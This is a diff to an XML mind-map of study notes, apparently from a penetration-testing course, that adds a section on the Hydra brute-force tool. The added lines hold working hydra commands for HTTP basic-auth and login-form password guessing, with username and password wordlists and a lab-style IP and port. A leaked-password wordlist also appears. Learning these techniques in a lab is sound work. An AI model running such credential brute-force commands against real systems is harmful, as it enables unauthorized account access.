@@ -1458,6 +1458,7 @@
 <node TEXT="grep -E &apos;[0-9]&apos; darkweb2017-lowercase.txt &gt; darkweb2017-number.txt" ID="ID_1335527297" CREATED="1798000868898" MODIFIED="1798000869591"/>
 <node TEXT="wc -l darkweb2017-number.txt" ID="ID_612961920" CREATED="1798000875673" MODIFIED="1798000876286"/>
 </node>
+<node TEXT="Hydra" ID="ID_923613380" CREATED="1798086321335" MODIFIED="1798086323927">
 <node TEXT="HTTP Authentication" ID="ID_393477800" CREATED="1798001275944" MODIFIED="1798001276638">
 <node TEXT="Example:" ID="ID_1965836375" CREATED="1798003443781" MODIFIED="1798003449089">
 <node TEXT="GET /protected_resource HTTP/1.1&#xa;Host: www.example.com&#xa;Authorization: Basic YWxpY2U6c2VjcmV0MTIz" ID="ID_1292576548" CREATED="1798003449350" MODIFIED="1798003450342"/>
@@ -1466,6 +1467,16 @@
 <node TEXT="hydra -l basic-auth-user -P 2023-200_most_used_passwords.txt 127.0.0.1 http-get / -s 81" ID="ID_1498738883" CREATED="1798003492448" MODIFIED="1798003493967">
 <node TEXT="-l: username" ID="ID_1990779625" CREATED="1798005443185" MODIFIED="1798005449558"/>
 <node TEXT="-s port" ID="ID_441310709" CREATED="1798005450520" MODIFIED="1798005453360"/>
+</node>
+</node>
+</node>
+<node TEXT="Login Forms" ID="ID_667134971" CREATED="1798084459695" MODIFIED="1798084461700">
+<node TEXT="hydra [options] target http-post-form &quot;path:params:condition_string&quot;" ID="ID_492833743" CREATED="1798084479827" MODIFIED="1798084481150"/>
+<node TEXT=" Condition String" ID="ID_286634176" CREATED="1798084968317" MODIFIED="1798084968860">
+<node TEXT="hydra ... http-post-form &quot;/login:user=^USER^&amp;pass=^PASS^:F=Invalid credentials&quot;" ID="ID_885793925" CREATED="1798085537092" MODIFIED="1798085538540"/>
+<node TEXT="hydra ... http-post-form &quot;/login:user=^USER^&amp;pass=^PASS^:S=302&quot;" ID="ID_1069537253" CREATED="1798085563487" MODIFIED="1798085564539"/>
+<node TEXT="hydra ... http-post-form &quot;/login:user=^USER^&amp;pass=^PASS^:S=Dashboard&quot;" ID="ID_690694150" CREATED="1798085604689" MODIFIED="1798085606212"/>
+<node TEXT="hydra -L top-usernames-shortlist.txt -P 2023-200_most_used_passwords.txt -f 154.57.164.82 -s 37715 http-post-form &quot;/:username=^USER^&amp;password=^PASS^:F=Invalid credentials&quot;" ID="ID_4442124" CREATED="1798086192633" MODIFIED="1798086193689"/>
 </node>
 </node>
 </node>
